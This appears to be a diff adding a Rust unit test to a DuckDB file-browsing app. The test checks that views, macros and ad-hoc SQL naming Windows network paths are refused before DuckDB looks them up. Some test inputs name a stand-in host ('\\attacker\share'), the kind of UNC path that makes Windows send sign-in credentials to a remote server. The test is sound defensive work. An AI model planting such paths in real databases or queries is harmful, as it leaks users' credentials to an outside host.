@@ -674,6 +674,80 @@ mod tests {
         assert_eq!(out.rows, 5);
     }
 
+    /// HDS-088 on Windows: DuckDB looks a path up (an SMB sign-in for
+    /// `\\host\share`) before its file allowlist refuses it. A view or macro
+    /// of a browsed DuckDB file that names a network path, or computes a path
+    /// when it runs, is therefore refused by this app before DuckDB binds it:
+    /// the message is the app's own, not DuckDB's "disabled by configuration".
+    #[test]
+    fn duckdb_file_views_naming_network_paths_are_refused_before_duckdb_binds_them() {
+        let d = tempfile::tempdir().expect("tempdir");
+        // On Linux `//tmp/...` is the local /tmp, so DuckDB can create the
+        // views; on Windows the same text is a share on the host `tmp`.
+        let csv = d.path().join("x.csv");
+        std::fs::write(&csv, "a\n1\n").expect("write");
+        let net = quote_literal(&format!("/{}", csv.display()));
+        let p = d.path().join("shared.duckdb");
+        {
+            let c = Connection::open(&p).expect("open");
+            c.execute_batch(&format!(
+                "CREATE TABLE orders AS SELECT range AS id FROM range(5);
+                 CREATE VIEW unc_text AS SELECT * FROM read_text({net});
+                 CREATE VIEW slash_scan AS SELECT * FROM {net};
+                 CREATE VIEW in_list AS SELECT * FROM read_csv_auto([{net}]);
+                 CREATE VIEW computed AS SELECT * FROM read_text(concat('/', {local}));
+                 CREATE VIEW sql_text AS SELECT * FROM query('SELECT 1');
+                 CREATE MACRO m() AS (SELECT count(*) FROM read_text({net}));
+                 CREATE VIEW via_macro AS SELECT m() AS n;
+                 CREATE MACRO tm() AS TABLE SELECT * FROM read_text({net});
+                 CREATE VIEW via_table_macro AS SELECT * FROM tm();
+                 CREATE VIEW nested AS SELECT * FROM orders WHERE id IN (SELECT 1 FROM unc_text);",
+                local = quote_literal(&csv.display().to_string()),
+            ))
+            .expect("seed");
+        }
+        for view in [
+            "unc_text",
+            "slash_scan",
+            "in_list",
+            "computed",
+            "sql_text",
+            "via_macro",
+            "via_table_macro",
+            "nested",
+        ] {
+            let e = TabularDataset::open_duckdb_table(&p, "main", view)
+                .err()
+                .unwrap_or_else(|| panic!("{view} was opened"));
+            let e = e.to_string();
+            assert!(
+                !e.contains("disabled by configuration"),
+                "{view}: DuckDB saw the path: {e}"
+            );
+            assert!(e.contains("not opened"), "{view}: {e}");
+        }
+        // Ad-hoc SQL in the browse session is checked the same way.
+        let ds = TabularDataset::open_duckdb_table(&p, "main", "orders").expect("table");
+        for sql in [
+            r"SELECT * FROM read_text('\\attacker\share\x')",
+            r"SELECT * FROM '\\?\UNC\attacker\share\x.csv'",
+            "SELECT * FROM source_db.main.unc_text",
+            "SELECT m()",
+            "CREATE TEMP TABLE x AS SELECT * FROM source_db.main.unc_text",
+        ] {
+            let e = ds.query(sql, 1).expect_err(sql).to_string();
+            assert!(!e.contains("disabled by configuration"), "{sql}: {e}");
+        }
+        // Text that looks like a path is still fine as data.
+        let (rows, _) = ds
+            .query(
+                "SELECT count(*) FROM dataset WHERE '//not/a/file' <> 'x'",
+                1,
+            )
+            .expect("data");
+        assert_eq!(rows.rows[0][0].as_deref(), Some("5"));
+    }
+
     #[test]
     fn rejects_non_database_files() {
         let d = tempfile::tempdir().expect("tempdir");
